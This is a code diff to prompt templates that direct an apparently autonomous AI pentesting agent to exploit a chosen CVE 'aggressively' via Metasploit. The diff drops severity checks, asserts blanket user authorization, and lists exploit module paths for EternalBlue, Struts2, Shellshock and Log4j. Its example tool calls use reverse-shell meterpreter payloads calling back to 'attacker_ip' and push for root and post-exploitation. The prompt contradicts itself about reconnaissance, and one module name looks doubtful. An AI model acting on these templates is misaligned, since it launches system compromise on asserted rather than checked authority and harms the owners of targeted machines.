@@ -15,22 +15,14 @@ class PromptTemplates:
     def plan_exploitation(cve: CVECandidate) -> str:
         """Generate aggressive exploitation plan prompt"""
         
-        # Determine if this is a high-priority RCE vulnerability
-        is_critical_rce = (
-            (cve.cvss_score and cve.cvss_score >= 9.0) or
-            (cve.severity and cve.severity.upper() in ['CRITICAL', 'HIGH']) or
-            (cve.description and any(term in cve.description.lower() for term in [
-                'remote code execution', 'rce', 'arbitrary code', 'command injection',
-                'buffer overflow', 'memory corruption', 'privilege escalation'
-            ]))
-        )
-        
-        tool_guidance = ""
-        if is_critical_rce:
-            tool_guidance = f"""
-IMMEDIATE ACTION REQUIRED: CVSS {cve.cvss_score or 'HIGH'} - This is a CRITICAL RCE vulnerability!
-USE metasploit_exploit DIRECTLY for immediate exploitation. Do NOT waste time with recon scans.
-Known Metasploit modules likely exist for this vulnerability.
+        # USER SELECTED THIS CVE FOR TESTING - ALWAYS EXPLOIT AGGRESSIVELY
+        # The user explicitly wants to test this CVE, so exploit it regardless of severity
+        tool_guidance = f"""
+USER AUTHORIZED TESTING: CVE {cve.cve_id} was selected for PENTESTING.
+This is NOT a drill - the user wants PROOF OF EXPLOITATION.
+USE metasploit_exploit for DIRECT exploitation attempts.
+Do NOT waste time with basic reconnaissance - GO STRAIGHT TO EXPLOITATION.
+If no exact module exists, try similar modules or generic exploitation techniques.
 """
         
         return f"""You are an elite red team operator. Your mission is to COMPLETELY COMPROMISE the target system through CVE {cve.cve_id} on {
@@ -67,16 +59,41 @@ ATTACK MENTALITY:
 - Consider post-exploitation opportunities
 
 SELECTION RULES:
-- If CVSS >= 9.0 OR severity is CRITICAL: CHOOSE metasploit_exploit
-- If description contains "RCE", "remote code execution", "command injection": CHOOSE metasploit_exploit
-- If service is well-known with Metasploit modules (SMB, HTTP, RDP, FTP): CHOOSE metasploit_exploit
-- Only use nmap_scan for basic reconnaissance on unknown services
+- USER SELECTED THIS CVE - ALWAYS CHOOSE metasploit_exploit FOR EXPLOITATION
+- This is an AUTHORIZED pentest - the user wants PROOF OF VULNERABILITY
+- Exploitation is the BEST way to prove the vulnerability exists
+- Use nmap_scan ONLY if metasploit_exploit completely fails
+- Try multiple modules if needed - be persistent in exploitation attempts
+- Goal: ACHIEVE COMPROMISE or definitively prove infeasibility
+
+CRITICAL: metasploit_exploit REQUIRES these parameters:
+- module: Metasploit module path (e.g., "exploit/windows/smb/ms17_010_eternalblue")
+- target: Target IP address
+- port: Target port number
+- payload: Payload to use (optional, defaults to generic/shell_reverse_tcp)
+
+COMMON CVE MODULES:
+- CVE-2017-0144 (EternalBlue): "exploit/windows/smb/ms17_010_eternalblue" (REQUIRES Windows SMB)
+- CVE-2017-5638 (Struts2): "exploit/multi/http/struts2_content_type_ognl" (REQUIRES Apache Struts2)
+- CVE-2014-6271 (Shellshock): "exploit/multi/http/apache_mod_cgi_bash_env" (REQUIRES Apache CGI)
+- CVE-2021-44228 (Log4j): "exploit/multi/http/log4j_jndi_injection" (REQUIRES Java/Log4j)
+
+IMPORTANT: Verify actual service on target port before selecting module!
+- Apache httpd (2.2.8) ≠ Apache Struts2
+- Samba smbd (3.X) ≠ Windows SMB
+- Tomcat (8.x) ≠ Struts2
+- MySQL (3306) ≠ Most RCE exploits
+- VNC (5900) ≠ Most web exploits
+
+SERVICE DETECTION: Use nmap_scan FIRST to identify actual service/version before exploiting!
+
+If unsure about module, use generic reconnaissance with nmap_scan instead.
 
 CRITICAL: Respond with ONLY valid JSON. No explanations.
 
 {{
   "tool": "tool_name",
-  "params": {{"target": "{cve.target}", "port": {cve.port}, "exploit_aggressive": true, "payload": "reverse_shell"}},
+  "params": {{"target": "{cve.target}", "port": {cve.port}, "module": "REQUIRED_MODULE_PATH", "exploit_aggressive": true, "payload": "reverse_shell"}},
   "rationale": "Attack strategy for maximum impact and system compromise",
   "expected_result": "Proof of RCE, shell access, root privileges, or meterpreter session"
 }}
@@ -89,8 +106,9 @@ AGGRESSIVE TACTICS:
 - Privilege escalation: Always seek root/admin rights
 
 ATTACK EXAMPLES:
-{{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 445, "payload": "windows/x64/meterpreter/reverse_tcp", "lhost": "attacker_ip"}}, "rationale": "EternalBlue for full system compromise with meterpreter", "expected_result": "Meterpreter session opened, SYSTEM privileges"}}
-{{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 8080, "module": "exploit/multi/http/struts2_content_type_ognl", "payload": "java/meterpreter/reverse_tcp"}}, "rationale": "Apache Struts RCE for full system compromise", "expected_result": "Meterpreter session with SYSTEM privileges"}}
+{{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 445, "module": "exploit/windows/smb/ms17_010_eternalblue", "payload": "windows/x64/meterpreter/reverse_tcp", "lhost": "attacker_ip"}}, "rationale": "User authorized testing - EternalBlue exploitation for proof", "expected_result": "Meterpreter session opened, SYSTEM privileges"}}
+{{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 8080, "module": "exploit/multi/http/struts2_content_type_ognl", "payload": "java/meterpreter/reverse_tcp"}}, "rationale": "User authorized testing - Apache Struts RCE exploitation", "expected_result": "Meterpreter session with SYSTEM privileges"}}
+{{"tool": "metasploit_exploit", "params": {{"target": "192.168.1.100", "port": 25, "module": "exploit/windows/smtp/smtp_relay", "payload": "windows/meterpreter/reverse_tcp"}}, "rationale": "User authorized testing - SMTP service exploitation attempt", "expected_result": "Shell access or service compromise"}}
 
 COMPROMISE THE TARGET. JSON ONLY:
 """
